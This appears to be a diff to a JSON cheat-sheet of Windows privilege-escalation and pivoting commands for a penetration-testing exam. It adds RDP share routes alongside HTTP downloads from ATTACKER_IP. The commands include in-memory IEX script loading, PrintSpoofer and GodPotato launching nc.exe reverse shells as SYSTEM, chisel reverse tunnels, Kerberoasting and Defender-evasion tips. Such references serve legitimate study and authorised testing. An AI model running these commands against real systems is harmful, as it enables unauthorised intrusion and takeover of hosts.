@@ -15625,8 +15625,61 @@
     "section": "ON THE BOX"
    },
    {
+    "cmd": "remmina -n",
+    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "section": "ON THE BOX",
+    "route": "RDP",
+    "env": "kali"
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
+    "section": "ON THE BOX",
+    "route": "RDP",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Remmina is not set up"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\winPEASx64.exe C:\\Users\\Public\\wp.exe",
+    "explanation": "On the box: winPEAS from the shared drive",
+    "section": "ON THE BOX",
+    "route": "RDP"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "certutil -urlcache -f http://<KALI_IP>:8081/winPEASx64.exe C:\\Users\\Public\\wp.exe",
+    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
+    "section": "ON THE BOX",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
     "cmd": "powershell -c \"iwr http://<KALI_IP>:8081/winPEASx64.exe -OutFile C:\\Users\\Public\\wp.exe\"",
-    "explanation": "Pull winPEAS from ~/evil (python3 -m http.server 8081 on Kali). Runs from cmd and from evil-winrm",
+    "explanation": "The PowerShell form",
+    "section": "ON THE BOX",
+    "route": "RDP",
+    "fallback": true
+   },
+   {
+    "cmd": "certutil -urlcache -f http://<KALI_IP>:8081/winPEASx64.exe C:\\Users\\Public\\wp.exe",
+    "explanation": "winPEAS from ~/evil (python3 -m http.server 8081 on Kali)",
+    "section": "ON THE BOX",
+    "route": "evil-winrm / rev shell"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://<KALI_IP>:8081/winPEASx64.exe -OutFile C:\\Users\\Public\\wp.exe\"",
+    "explanation": "The PowerShell form - runs from cmd and from evil-winrm",
+    "section": "ON THE BOX",
+    "route": "evil-winrm / rev shell",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Users\\Public\\wp.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
     "section": "ON THE BOX"
    },
    {
@@ -15639,9 +15692,7 @@
     "explanation": "A user with no rights here can be local admin on the next host. Spray the account across the set before escalating anywhere",
     "section": "FROM KALI · domain user",
     "env": "kali"
-   }
-  ],
-  "alternatives": [
+   },
    {
     "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
     "explanation": "Kerberoast every service account. Needs nothing on the box. Crack with hashcat -m 13100",
@@ -15733,7 +15784,9 @@
     "id": "cmd",
     "label": "cmd · RDP / rev shell"
    }
-  ]
+  ],
+  "pickerLabel": "I am on the box via",
+  "pickerAll": "show all"
  },
  {
   "id": "v3-sa-41",
@@ -16014,11 +16067,20 @@
     "env": "kali"
    },
    {
-    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
-    "explanation": "Connect with ~/evil mapped as a drive - no web server and no listener on this route",
+    "cmd": "remmina -n",
+    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
     "section": "KALI",
     "route": "RDP",
     "env": "kali"
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
+    "section": "KALI",
+    "route": "RDP",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Remmina is not set up"
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
@@ -16106,9 +16168,24 @@
    },
    {
     "cmd": "copy \\\\tsclient\\evil\\PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
-    "explanation": "The potato, over the mapped drive",
+    "explanation": "The potato, from the shared drive",
     "section": "DOWNLOAD",
     "route": "RDP"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
+    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
+    "section": "DOWNLOAD",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\ps.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "DOWNLOAD",
+    "route": "RDP",
+    "fallback": true
    },
    {
     "cmd": "copy \\\\tsclient\\evil\\GodPotato-NET4.exe C:\\Windows\\Temp\\gp.exe",
@@ -16117,12 +16194,33 @@
     "route": "RDP"
    },
    {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/GodPotato-NET4.exe C:\\Windows\\Temp\\gp.exe",
+    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
+    "section": "DOWNLOAD",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/GodPotato-NET4.exe -OutFile C:\\Windows\\Temp\\gp.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "DOWNLOAD",
+    "route": "RDP",
+    "fallback": true
+   },
+   {
     "cmd": "copy \\\\tsclient\\evil\\nc.exe C:\\Windows\\Temp\\nc.exe",
     "explanation": "nc.exe, only if you want a callback shell as well",
     "section": "DOWNLOAD",
     "route": "RDP",
     "fallback": true,
     "useWhen": "you want the SYSTEM shell in a separate listener"
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\nc.exe C:\\Windows\\Temp\\ps.exe C:\\Windows\\Temp\\gp.exe\"",
+    "explanation": "nc.exe first: without it the potato fails with 'CreateProcessAsUser() failed. Error: 2' (file not found) even though it got SYSTEM. Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "RUN",
+    "route": "evil-winrm"
    },
    {
     "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
@@ -16139,6 +16237,12 @@
     "useWhen": "sc.exe query spooler says not running or access denied, or PrintSpoofer fails"
    },
    {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\nc.exe C:\\Windows\\Temp\\ps.exe C:\\Windows\\Temp\\gp.exe\"",
+    "explanation": "nc.exe first: without it the potato fails with 'CreateProcessAsUser() failed. Error: 2' (file not found) even though it got SYSTEM. Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "RUN",
+    "route": "Rev shell (cmd)"
+   },
+   {
     "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
     "explanation": "PrintSpoofer (spooler RUNNING): runs nc.exe as SYSTEM and your listener gets the shell. Use -c with a callback - -i hangs over WinRM and a reverse shell",
     "section": "RUN",
@@ -16151,6 +16255,12 @@
     "route": "Rev shell (cmd)",
     "fallback": true,
     "useWhen": "sc.exe query spooler says not running or access denied, or PrintSpoofer fails"
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\ps.exe C:\\Windows\\Temp\\gp.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "RUN",
+    "route": "RDP"
    },
    {
     "cmd": "C:\\Windows\\Temp\\ps.exe -i -c cmd",
@@ -16472,19 +16582,30 @@
   "commands": [
    {
     "cmd": "whoami /all & systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\" & netstat -ano | findstr LISTENING & sc query state= all | findstr /i \"SERVICE_NAME\" & schtasks /query /fo LIST | findstr \"TaskName\"",
-    "explanation": "Instant situational awareness in one line before you transfer anything: privileges, OS, listening ports, services and scheduled tasks"
+    "explanation": "Instant situational awareness in one line before you transfer anything: privileges, OS, listening ports, services and scheduled tasks",
+    "section": "FIRST LOOK"
    },
    {
-    "cmd": "certutil -urlcache -f http://<KALI_IP>:8081/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
-    "explanation": "On the target. Serve it from Kali first: cp /usr/share/peass/winpeas/winPEASx64.exe . && python3 -m http.server 8081"
+    "cmd": "remmina -n",
+    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "env": "kali"
    },
    {
-    "cmd": "start /b C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt 2>&1",
-    "explanation": "Run it in the background to a file, the way the mentor sessions do, and keep enumerating by hand while it runs. Watching it scroll is the time sink"
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Remmina is not set up"
    },
    {
-    "cmd": "type C:\\Windows\\Temp\\wp.txt | findstr /i /c:\"SeImpersonate\" /c:\"SeBackup\" /c:\"SeRestore\" /c:\"AlwaysInstallElevated\" /c:\"Unquoted\" /c:\"Modifiable\" /c:\"password\" /c:\"cmdkey\"",
-    "explanation": "First read of the file: the eight words that have ended exam machines. Then the reading card for the rest of it"
+    "cmd": "copy \\\\tsclient\\evil\\winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
+    "explanation": "On the box: winPEAS from the shared drive",
+    "section": "TRANSFER",
+    "route": "RDP"
    }
   ],
   "links": [
@@ -16563,47 +16684,149 @@
   ],
   "alternatives": [
    {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
+    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "fallback": true
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
+    "explanation": "winPEAS from ~/evil (python3 -m http.server 8081 on Kali)",
+    "section": "TRANSFER",
+    "route": "evil-winrm / rev shell"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "TRANSFER",
+    "route": "evil-winrm / rev shell",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\wp.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "TRANSFER"
+   },
+   {
+    "cmd": "start /b C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt 2>&1",
+    "explanation": "Run it in the background to a file, the way the mentor sessions do, and keep enumerating by hand while it runs. Watching it scroll is the time sink",
+    "section": "RUN"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\wp.exe fast > C:\\Windows\\Temp\\wp.txt",
+    "explanation": "Fast mode skips the slow filesystem searches - the right first pass when you are time-boxed; rerun full later",
+    "section": "RUN",
+    "fallback": true,
+    "useWhen": "you are time-boxed - fast mode skips the slow filesystem searches"
+   },
+   {
+    "cmd": "type C:\\Windows\\Temp\\wp.txt | findstr /i /c:\"SeImpersonate\" /c:\"SeBackup\" /c:\"SeRestore\" /c:\"AlwaysInstallElevated\" /c:\"Unquoted\" /c:\"Modifiable\" /c:\"password\" /c:\"cmdkey\"",
+    "explanation": "First read of the file: the eight words that have ended exam machines. Then the reading card for the rest of it",
+    "section": "RUN"
+   },
+   {
     "cmd": "download C:\\Windows\\Temp\\wp.txt wp.txt",
-    "explanation": "Inside evil-winrm: pull the capture back to Kali. From a plain shell use the nc or smbserver route on the File Transfers card"
+    "explanation": "Inside evil-winrm: pull the capture back to Kali. From a plain shell use the nc or smbserver route on the File Transfers card",
+    "section": "RUN"
    },
    {
     "cmd": "peasread wp.txt",
     "explanation": "Peasread 2.0 on the capture: token privileges, AlwaysInstallElevated, AutoLogon, unquoted and modifiable services, DLL hijack folders, PowerShell history and stored credentials first, each with the next command. It reads PowerShell and cmd captures that the PEASS-ng parsers crash on",
-    "env": "kali"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\wp.exe fast > C:\\Windows\\Temp\\wp.txt",
-    "explanation": "Fast mode skips the slow filesystem searches - the right first pass when you are time-boxed; rerun full later"
+    "env": "kali",
+    "section": "RUN"
    },
    {
     "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerUp.ps1'); Invoke-AllChecks\"",
     "explanation": "PowerUp Invoke-AllChecks - in-memory, focused on service misconfigs and autologon creds",
-    "note": "Fileless, so it often survives where the WinPEAS EXE is caught."
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
-    "explanation": "Seatbelt -group=all - security-focused host survey"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\sb.exe -group=all",
-    "explanation": "Run it"
-   },
-   {
-    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PrivescCheck.ps1'); Invoke-PrivescCheck -Extended\"",
-    "explanation": "PrivescCheck -Extended - another in-memory PowerShell check, a good alternative to PowerUp"
-   },
-   {
-    "cmd": "copy \\\\tsclient\\evil\\winpeas.exe C:\\Windows\\Temp\\winpeas.exe",
-    "explanation": "[RDP] Copy WinPEAS from the \\\\tsclient\\evil drive share and run it - no HTTP transfer needed",
-    "note": "Only works in an RDP session with drive redirection and an evil share mounted."
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\winpeas.exe",
-    "explanation": "Run it"
+    "note": "Fileless, so it often survives where the WinPEAS EXE is caught.",
+    "section": "POWERUP",
+    "route": "evil-winrm / rev shell"
    },
    {
     "cmd": "copy \\\\tsclient\\evil\\PowerUp.ps1 C:\\Windows\\Temp\\PowerUp.ps1",
-    "explanation": "[RDP] Copy PowerUp.ps1 from the drive share"
+    "explanation": "On the box: PowerUp from the shared drive",
+    "section": "POWERUP",
+    "route": "RDP"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/PowerUp.ps1 -OutFile C:\\Windows\\Temp\\PowerUp.ps1\"",
+    "explanation": "Pull it over HTTP instead",
+    "section": "POWERUP",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\PowerUp.ps1\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "POWERUP",
+    "route": "RDP"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"Import-Module C:\\Windows\\Temp\\PowerUp.ps1; Invoke-AllChecks\"",
+    "explanation": "PowerUp Invoke-AllChecks from the copied file - service misconfigs and autologon creds",
+    "section": "POWERUP",
+    "route": "RDP"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
+    "explanation": "On the box: Seatbelt from the shared drive",
+    "section": "SEATBELT",
+    "route": "RDP"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
+    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
+    "section": "SEATBELT",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile C:\\Windows\\Temp\\sb.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "SEATBELT",
+    "route": "RDP",
+    "fallback": true
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
+    "explanation": "Seatbelt from ~/evil (python3 -m http.server 8081 on Kali)",
+    "section": "SEATBELT",
+    "route": "evil-winrm / rev shell"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile C:\\Windows\\Temp\\sb.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "SEATBELT",
+    "route": "evil-winrm / rev shell",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\sb.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "SEATBELT"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\sb.exe -group=all",
+    "explanation": "Seatbelt -group=all - security-focused host survey",
+    "section": "SEATBELT"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PrivescCheck.ps1'); Invoke-PrivescCheck -Extended\"",
+    "explanation": "PrivescCheck -Extended - another in-memory PowerShell check, a good alternative to PowerUp",
+    "section": "SEATBELT"
    }
   ],
   "seeAlso": [
@@ -16613,7 +16836,10 @@
     "why": "the output, section by section, routed to its card"
    }
   ],
-  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py."
+  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py.",
+  "workflow": true,
+  "pickerLabel": "I am on the box via",
+  "pickerAll": "show all"
  },
  {
   "id": "v4-wpe-read",
@@ -16799,19 +17025,29 @@
   "commands": [
    {
     "cmd": "netstat -ano | findstr LISTENING",
-    "explanation": "List every listening port - watch for services on 127.0.0.1 or unusual high ports"
+    "explanation": "List every listening port - watch for services on 127.0.0.1 or unusual high ports",
+    "section": "FIND"
    },
    {
     "cmd": "netstat -ano | findstr 127.0.0.1",
-    "explanation": "Narrow to localhost-only listeners - these are invisible externally and need forwarding"
+    "explanation": "Narrow to localhost-only listeners - these are invisible externally and need forwarding",
+    "section": "FIND"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/chisel.exe C:\\Windows\\Temp\\chisel.exe",
-    "explanation": "Transfer chisel to the target"
+    "cmd": "remmina -n",
+    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "env": "kali"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\chisel.exe client ATTACKER_IP:8000 R:8888:127.0.0.1:8888",
-    "explanation": "Reverse-forward the internal port back to your Kali box"
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Remmina is not set up"
    }
   ],
   "links": [
@@ -16887,17 +17123,65 @@
   ],
   "alternatives": [
    {
+    "cmd": "copy \\\\tsclient\\evil\\chisel.exe C:\\Windows\\Temp\\chisel.exe",
+    "explanation": "On the box: chisel from the shared drive",
+    "section": "TRANSFER",
+    "route": "RDP"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/chisel.exe C:\\Windows\\Temp\\chisel.exe",
+    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/chisel.exe -OutFile C:\\Windows\\Temp\\chisel.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "fallback": true
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/chisel.exe C:\\Windows\\Temp\\chisel.exe",
+    "explanation": "chisel from ~/evil (python3 -m http.server 8081 on Kali)",
+    "section": "TRANSFER",
+    "route": "evil-winrm / rev shell"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/chisel.exe -OutFile C:\\Windows\\Temp\\chisel.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "TRANSFER",
+    "route": "evil-winrm / rev shell",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\chisel.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "TRANSFER"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\chisel.exe client ATTACKER_IP:8000 R:8888:127.0.0.1:8888",
+    "explanation": "Reverse-forward the internal port back to your Kali box",
+    "section": "FORWARD"
+   },
+   {
     "cmd": "powershell -c \"Test-NetConnection -Port <PORT> <HOST>\"",
-    "explanation": "Port check from a Windows foothold with nothing uploaded - the course method when you cannot run nmap there"
+    "explanation": "Port check from a Windows foothold with nothing uploaded - the course method when you cannot run nmap there",
+    "section": "NOTHING UPLOADED"
    },
    {
     "cmd": "powershell -c \"1..1024 | % {echo ((New-Object Net.Sockets.TcpClient).Connect('<HOST>',$_)) 'open ' + $_} 2>$null\"",
-    "explanation": "A range scan in pure .NET. Slow, but it needs no binary and no outbound connection of its own"
+    "explanation": "A range scan in pure .NET. Slow, but it needs no binary and no outbound connection of its own",
+    "section": "NOTHING UPLOADED"
    },
    {
     "cmd": "netsh interface portproxy add v4tov4 listenport=8888 listenaddress=0.0.0.0 connectport=8888 connectaddress=127.0.0.1",
     "explanation": "Windows built-in portproxy - forward the port with no extra tooling",
-    "note": "Opens the port externally on the target (listenaddress 0.0.0.0), which is noisier than a reverse tunnel; remove it afterwards."
+    "note": "Opens the port externally on the target (listenaddress 0.0.0.0), which is noisier than a reverse tunnel; remove it afterwards.",
+    "section": "NOTHING UPLOADED"
    }
   ],
   "conditional": {
@@ -16909,7 +17193,10 @@
     "id": "v3-pivot-0",
     "why": "ligolo-ng, the installed pivot tool, step by step"
    }
-  ]
+  ],
+  "workflow": true,
+  "pickerLabel": "I am on the box via",
+  "pickerAll": "show all"
  },
  {
   "id": "v3-sa-38",
@@ -17515,11 +17802,25 @@
   "commands": [
    {
     "cmd": "systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\" /C:\"System Type\"",
-    "explanation": "Pull the OS name, version and architecture - the three fields that drive exploit matching"
+    "explanation": "Pull the OS name, version and architecture - the three fields that drive exploit matching",
+    "section": "IDENTIFY"
    },
    {
     "cmd": "wmic qfe list brief",
-    "explanation": "List installed hotfixes; gaps are what a missing-patch exploit depends on"
+    "explanation": "List installed hotfixes; gaps are what a missing-patch exploit depends on",
+    "section": "IDENTIFY"
+   },
+   {
+    "cmd": "Get-HotFix | Sort-Object InstalledOn",
+    "explanation": "PowerShell fallback for the patch list when wmic is missing or denied",
+    "section": "IDENTIFY",
+    "fallback": true,
+    "useWhen": "wmic is missing or denied"
+   },
+   {
+    "cmd": "Get-CimInstance -Class win32_quickfixengineering | Where-Object { $_.Description -eq \"Security Update\" }",
+    "explanation": "Which patches are actually installed. Match the exploit to the build before running anything that can crash the box",
+    "section": "IDENTIFY"
    }
   ],
   "links": [
@@ -17590,34 +17891,84 @@
   ],
   "alternatives": [
    {
-    "cmd": "Get-HotFix | Sort-Object InstalledOn",
-    "explanation": "PowerShell fallback for the patch list when wmic is missing or denied"
-   },
-   {
-    "cmd": "Get-CimInstance -Class win32_quickfixengineering | Where-Object { $_.Description -eq \"Security Update\" }",
-    "explanation": "Which patches are actually installed. Match the exploit to the build before running anything that can crash the box"
-   },
-   {
     "cmd": "systeminfo",
-    "explanation": "Full systeminfo dump when you need the complete hotfix list and environment"
+    "explanation": "Full systeminfo dump when you need the complete hotfix list and environment",
+    "section": "IDENTIFY"
    },
    {
     "cmd": "python3 wes.py sysinfo.txt -i \"Elevation of Privilege\" --exploits-only",
     "explanation": "wesng on Kali against the saved systeminfo - privesc CVEs with public exploits only",
-    "note": "Run on Kali against a systeminfo you exported; keep the WES database current."
+    "note": "Run on Kali against a systeminfo you exported; keep the WES database current.",
+    "section": "IDENTIFY"
+   },
+   {
+    "cmd": "remmina -n",
+    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "env": "kali"
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Remmina is not set up"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\exploit.exe C:\\Windows\\Temp\\exploit.exe",
+    "explanation": "On the box: the exploit from the shared drive",
+    "section": "TRANSFER",
+    "route": "RDP"
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/exploit.exe C:\\Windows\\Temp\\exploit.exe",
-    "explanation": "Transfer and run the chosen kernel exploit",
-    "note": "A kernel exploit can blue-screen the box; use a tested build and expect you may need a revert."
+    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/exploit.exe -OutFile C:\\Windows\\Temp\\exploit.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "fallback": true
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/exploit.exe C:\\Windows\\Temp\\exploit.exe",
+    "explanation": "The chosen exploit from ~/evil (python3 -m http.server 8081 on Kali)",
+    "section": "TRANSFER",
+    "route": "evil-winrm / rev shell"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/exploit.exe -OutFile C:\\Windows\\Temp\\exploit.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "TRANSFER",
+    "route": "evil-winrm / rev shell",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\exploit.exe\"",
+    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "section": "TRANSFER"
    },
    {
     "cmd": "C:\\Windows\\Temp\\exploit.exe",
-    "explanation": "Run it"
+    "explanation": "Run it",
+    "section": "RUN",
+    "note": "A kernel exploit can blue-screen the box; use a tested build and expect you may need a revert."
    }
   ],
   "install": "windows-exploit-suggester and wesng are not on this Kali: git clone https://github.com/bitsadmin/wesng (python3 wes.py --update, then wes.py sysinfo.txt). Set it up before the exam.",
-  "seeAlso": null
+  "seeAlso": null,
+  "workflow": true,
+  "pickerLabel": "I am on the box via",
+  "pickerAll": "show all"
  },
  {
   "id": "v3-sa-postwin-standalone",
@@ -17713,6 +18064,22 @@
     "env": "kali"
    },
    {
+    "cmd": "remmina -n",
+    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "section": "SHELL",
+    "route": "RDP session on the box",
+    "env": "kali"
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
